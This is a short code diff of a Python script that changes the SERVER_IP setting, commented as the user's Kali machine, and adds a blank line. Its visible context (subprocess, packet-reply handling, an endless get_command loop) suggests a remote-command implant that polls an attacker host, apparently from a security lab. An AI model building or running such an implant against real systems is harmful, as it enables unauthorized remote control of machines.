@@ -4,7 +4,7 @@ import base64
 import subprocess
 import time
 
-SERVER_IP = "192.168.206.217"  # Replace with your actual Kali IP
+SERVER_IP = "10.2.0.11"  # Replace with your actual Kali IP
 
 def get_command():
     def handle_reply(packet):
@@ -44,3 +44,4 @@ def get_command():
 
 while True:
     get_command()
+
